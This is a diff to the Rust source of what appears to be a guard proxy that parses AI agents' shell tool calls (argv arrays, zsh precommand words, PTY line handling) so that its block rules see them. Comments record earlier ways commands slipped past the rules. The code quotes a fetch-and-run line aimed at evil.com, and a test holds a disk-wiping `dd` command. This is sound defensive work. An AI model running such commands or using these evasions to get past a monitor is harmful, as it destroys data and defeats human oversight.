@@ -29,7 +29,10 @@ pub const WRAPPER_TOOLS: &[&str] = &[
     "run_command",
     "runCommand",
     "shell_exec",
-    // Codex's shell tool when the model catalog specifies `shell_type: "shell_command"`.
+    // Codex's shell tool when the model catalog says `shell_type:
+    // "shell_command"`, as ModelWarden's catalog does (review #23862). Codex
+    // 0.172 sends `exec_command` anyway (review #23859); a version that honours
+    // the catalog must not be an unread tool.
     "shell_command",
     "send_command_input",
     "terminal",
@@ -46,10 +49,10 @@ pub const WRAPPER_TOOLS: &[&str] = &[
     // change keys those rows by dialect instead of by spelling).
     "Monitor",
     // Mistral Vibe 3.0.4's process tools, reached from `run_typescript` code
-    // through its `tools.*` bridge, each with its own `pre_tool` hook (testing
-    // ). `process_start`'s `command` and `process_write`'s `text` are shell
-    // text (`TOOL_COMMAND_ARG_KEYS`). What the shell rules cannot see in them
-    // goes to `vibe_execution_surface`.
+    // through its `tools.*` bridge, each with its own `pre_tool` hook (Ledger
+    // #5008). `process_start`'s `command` and `process_write`'s `text` are
+    // shell text (`TOOL_COMMAND_ARG_KEYS`). What the shell rules cannot see in
+    // them goes to `vibe_execution_surface` (DV1).
     "process_start",
     "process_write",
     "python3",
@@ -123,10 +126,10 @@ pub fn wrapper_match_name<'a>(provider: &str, tool_name: &'a str) -> &'a str {
 }
 
 /// If `tool_name` is a known wrapper tool, return the underlying command
-/// string found in `args`. Returns `None` when the tool is not a wrapper
+/// string found in `args`.  Returns `None` when the tool is not a wrapper
 /// or no command-carrying argument is present.
 ///
-/// A command argument is read in three shapes:
+/// A command argument is read in three shapes (#23832/#23835):
 /// - a string, as written;
 /// - an argv array, as Codex's `shell` function sends it (`command: ["bash",
 ///   "-lc", "…"]`), joined with [`posix_join`] exactly as the proxy joins a
@@ -137,6 +140,9 @@ pub fn wrapper_match_name<'a>(provider: &str, tool_name: &'a str) -> &'a str {
 /// - a single program word with an `args` array beside it (`{command:
 ///   "bash", args: ["-lc", "…"]}`): the same argv split in two. A command
 ///   that is already a shell line keeps its own reading.
+///
+/// Before this, only strings were read: an array was no command at all, and
+/// every shell rule skipped the call on the proxy wire.
 pub fn extract_wrapped_command(tool_name: &str, args: &serde_json::Value) -> Option<String> {
     let (key, located) = locate_wrapped_command(tool_name, args)?;
     Some(match located {
@@ -162,7 +168,10 @@ pub struct WrappedCommandKey {
 /// rewritten command (a facts scope's own text, a normalizer variant). It
 /// puts the text back as a string under this key and drops a consumed
 /// `args`, so the rewritten call reads as that text alone whatever the
-/// original's shape.
+/// original's shape. Before this only a string command had a key: an argv
+/// call's scopes and variants kept the whole original, so a nested script's
+/// own reading and a decoded variant were never matched on it (review #24032:
+/// `["bash","-lc","echo x > <plugin copy>"]` Allow where the string Blocks).
 pub fn wrapped_command_key(tool_name: &str, args: &serde_json::Value) -> Option<WrappedCommandKey> {
     let (key, located) = locate_wrapped_command(tool_name, args)?;
     let consumed_args = match located {
@@ -211,7 +220,7 @@ fn locate_wrapped_command<'a>(
 /// The argv `value` holds under `key`: any array under `command`/`cmd`, where
 /// only a command can be, and an all-string array under the overloaded keys
 /// (`input`, `code`, `script`, `args`). Another array under those is not read
-/// as a command, as an object there is not.
+/// as a command, as an object there is not (review #23872).
 fn argv_at<'a>(key: &str, value: &'a serde_json::Value) -> Option<&'a [serde_json::Value]> {
     let argv = value.as_array()?;
     (matches!(key, "command" | "cmd") || argv.iter().all(serde_json::Value::is_string))
@@ -257,16 +266,17 @@ fn coerced_word(value: &serde_json::Value) -> String {
 }
 
 /// Whether a wrapper tool's command argument is there but is not text the
-/// shell rules can read in full: an empty argv, an argv element that is not
-/// a string (an object, a nested array, a number, a boolean or `null`), a NUL
-/// byte in the command or an argument, or a `command`/`cmd` that is neither
-/// text nor an argv. The built-in judge-tier row `wrapper_command_unreadable`
-/// reads it, so none of these is a silent Allow; [`extract_wrapped_command`]
-/// still reads what a lenient client would run, for every other rule. The keys
-/// are read in the same order as there; an object, or an array that is not all
-/// strings, under an overloaded key (`input`, `code`, `script`, `args`) is
-/// skipped, as an object was before ([`argv_at`]). A program word with an
-/// `args` beside it is read by [`program_args_unreadable`].
+/// shell rules can read in full (Orchestrator #23841, review #23844): an
+/// empty argv, an argv element that is not a string (an object, a nested
+/// array, a number, a boolean or `null`), a NUL byte in the command or an
+/// argument, or a `command`/`cmd` that is neither text nor an argv. The
+/// built-in judge-tier row `wrapper_command_unreadable` reads it, so none of
+/// these is a silent Allow; [`extract_wrapped_command`] still reads what a
+/// lenient client would run, for every other rule. The keys are read in the
+/// same order as there; an object, or an array that is not all strings,
+/// under an overloaded key (`input`, `code`, `script`, `args`) is skipped, as
+/// an object was before ([`argv_at`]). A program word with an `args` beside
+/// it is read by [`program_args_unreadable`].
 pub fn wrapped_command_unreadable(tool_name: &str, args: &serde_json::Value) -> bool {
     if !WRAPPER_TOOLS
         .iter()
@@ -304,8 +314,8 @@ pub fn wrapped_command_unreadable(tool_name: &str, args: &serde_json::Value) -> 
 /// not an array, when it is an unreadable argv, or when an argument holds
 /// shell syntax. A client that runs the form through a shell (Node's
 /// `spawn(command, args, {shell: true})` joins it unquoted) runs that syntax
-/// as code, which the quoted reading can't show. A command that is already a
-/// shell line keeps its own reading, and its `args` is not read.
+/// as code, which the quoted reading can't show (review #23864). A command that
+/// is already a shell line keeps its own reading, and its `args` is not read.
 fn program_args_unreadable(key: &str, command: &str, args: &serde_json::Value) -> bool {
     if !matches!(key, "command" | "cmd") || command.trim().contains(char::is_whitespace) {
         return false;
@@ -367,7 +377,7 @@ pub fn posix_join(argv: &[String]) -> String {
 /// A wrapper's text as the shell that runs it reads it. A terminal write
 /// (`process_write`) goes through a PTY, whose line discipline (ICRNL) turns
 /// every carriage return into Enter: `true\recho x` runs two commands, so each
-/// becomes its own line here. Other wrappers keep their text.
+/// becomes its own line here (review #5143). Other wrappers keep their text.
 fn as_shell_text(tool_name: &str, text: &str) -> String {
     if (tool_name.eq_ignore_ascii_case("process_write")
         || tool_name.eq_ignore_ascii_case("send_command_input"))
@@ -1681,16 +1691,18 @@ pub static PRIVESC_TOOLS: &[&str] = &[
 /// Words a shell looks through to the program they run, with any options
 /// after them: `command` and `builtin`, zsh's precommand modifiers
 /// `noglob`, `nocorrect` and `-`, and `time` (bash's `-p`). One list for
-/// every reader: the chmod rule's program word, [`all_command_tokens`], and
-/// the walker's registry, which has a row for each (pinned by the registry
-/// test). zsh's `repeat COUNT` is read beside them, since it takes a word.
+/// every reader, so they can't drift apart again (reviewer's hop probes; Reviewer
+/// #17520, review #17522): the chmod rule's program word,
+/// [`all_command_tokens`], and the walker's registry, which has a row for
+/// each (pinned by the registry test). zsh's `repeat COUNT` is read beside
+/// them, since it takes a word.
 pub const SHELL_PRECOMMAND_WORDS: [&str; 6] =
     ["command", "builtin", "noglob", "nocorrect", "-", "time"];
 
 /// The text of every `$(…)` (by bracket depth, nested ones too, `$((…))`
 /// included) and backtick substitution in a `repeat` count, quoting ignored:
 /// zsh's arithmetic may run any of them, so reading too many is the
-/// fail-safe side.
+/// fail-safe side (review #17610).
 fn substitution_bodies(text: &str) -> Vec<&str> {
     let bytes = text.as_bytes();
     let mut bodies = Vec::new();
@@ -1983,10 +1995,9 @@ fn all_command_tokens_depth(command: &str, depth: usize) -> Vec<String> {
                     commands.push(cmd);
                 }
             }
-            // If this token is an environment variable assignment at command
-            // position (e.g. VAR=<(curl evil.com) bash), we must KEEP
-            // at_command_position = true so the next token (bash) is extracted
-            // as the command head!
+            // Momus Fix #3: If this token is an environment variable assignment at command position
+            // (e.g. VAR=<(curl evil.com) bash), we must KEEP at_command_position = true so the
+            // next token (bash) is extracted as the command head!
             if at_command_position && t.contains('=') && !t.starts_with('-') {
                 // keep at_command_position = true
             } else {
@@ -2174,16 +2185,18 @@ fn all_command_tokens_depth(command: &str, depth: usize) -> Vec<String> {
             }
 
             // zsh's `repeat COUNT` runs the word after its one count word,
-            // whatever that is, and the `do` or `{` of its long forms. zsh
-            // evaluates the count, so a command substitution in it runs: its
-            // commands are read before the word is skipped, from every
-            // substitution in its source text, quoted ones included, since an
-            // arithmetic count expands a quoted `a[$(x)]` subscript too
-            // (fail-safe: more programs, never fewer).
+            // whatever that is, and the `do` or `{` of its long forms (Reviewer
+            // #17520, review #17522). zsh evaluates the count, so a command
+            // substitution in it runs: its commands are read before the word
+            // is skipped (review #17610), from every substitution in its source
+            // text, quoted ones included, since an arithmetic count expands a
+            // quoted `a[$(x)]` subscript too (fail-safe: more programs, never
+            // fewer).
             // zsh matches the word's unquoted text: `\noglob`, `n\oglob`,
-            // `'noglob'`, `no''glob` and `noglo"b"` are all the modifier. The
-            // token's value has its quotes removed but keeps a backslash, so
-            // both branches read it without any.
+            // `'noglob'`, `no''glob` and `noglo"b"` are all the modifier
+            // (review #17728). The token's value has its quotes removed but
+            // keeps a backslash, so both branches read it without any
+            // (matching too much only reaches a rule).
             let unescaped: std::borrow::Cow<str> = if basename.contains('\\') {
                 basename.replace('\\', "").into()
             } else {
@@ -2208,7 +2221,7 @@ fn all_command_tokens_depth(command: &str, depth: usize) -> Vec<String> {
                     i += 1;
                 }
                 // zsh also takes separators before the `do` or `{`
-                // (`repeat 3; do x; done`).
+                // (`repeat 3; do x; done`, review F2).
                 let mut opener = i;
                 while tokens
                     .get(opener)
@@ -2237,7 +2250,7 @@ fn all_command_tokens_depth(command: &str, depth: usize) -> Vec<String> {
                 }
                 i += 1;
                 while i < tokens.len() && tokens[i].len() > 1 && tokens[i].starts_with('-') {
-                    // `-v`/`-V` in any option word (`command -pv x`).
+                    // `-v`/`-V` in any option word (`command -pv x`, review F5).
                     if precommand == "command" && tokens[i][1..].contains(['v', 'V']) {
                         at_command_position = false;
                     }
@@ -2311,8 +2324,8 @@ mod tests {
         assert_eq!(extract_wrapped_command("read_file", &args), None);
     }
 
-    /// Vibe's process tools carry shell text. `process_write` reads its own
-    /// `text` key first; no other wrapper reads `text`.
+    /// DV1: Vibe's process tools carry shell text. `process_write` reads its
+    /// own `text` key first; no other wrapper reads `text`.
     #[test]
     fn vibe_process_tools_carry_shell_text_and_only_process_write_reads_text() {
         let start = serde_json::json!({"command": "cargo test", "cwd": "/work"});
@@ -2514,7 +2527,7 @@ mod tests {
 
     // ---- Round 11 Evasion Finding Tests ----
 
-    // ---- MCP gateway provider-scoped prefix strip ----
+    // ---- MCP gateway provider-scoped prefix strip (moat-expansion H4) ----
 
     #[test]
     fn mcp_provider_qualified_name_is_wrapper_matched_after_strip() {
@@ -2678,8 +2691,8 @@ mod tests {
         let cmds = all_command_tokens("sudo -u root dd if=/dev/zero of=/dev/sda");
         assert_eq!(cmds, vec!["sudo", "dd"]);
 
-        // CSS heredoc containing `dd` as a selector name must not trigger command token `dd`
-        let incident = "cat >> /path/to/project/crates/ui/static/admin.css <<'EOF'\n\n/* Status summary cards: compact rows. */\n.pm-status-grid {\n    display: grid;\n    grid-template-columns: repeat(auto-fill, minmax(230px, 1fr));\n    gap: 2px 22px;\n    margin: 0;\n}\n.pm-status-item dd {\n    margin: 0;\n    font-family: \"JetBrains Mono\", monospace;\n    font-size: 0.76rem;\n}\nEOF\ncd /path/to/project && cargo fmt --all -- --check";
+        // Incident payload
+        let incident = "cat >> /home/alice/projects/ModelWarden/modelwarden/assets/static/admin.css <<'EOF'\n\n/* Perimeter license/clock cards: compact rows, not the old 17-field grid. */\n.pm-license-grid {\n    display: grid;\n    grid-template-columns: repeat(auto-fill, minmax(230px, 1fr));\n    gap: 2px 22px;\n    margin: 0;\n}\n.pm-license-item dd {\n    margin: 0;\n    font-family: \"JetBrains Mono\", monospace;\n    font-size: 0.76rem;\n}\nEOF\ncd /home/alice/projects/ModelWarden/modelwarden-repo/modelwarden && cargo fmt --all -- --check";
         let cmds = all_command_tokens(incident);
         assert_eq!(cmds, vec!["cat", "cd", "cargo"]);
         assert!(!cmds.contains(&"dd".to_string()));
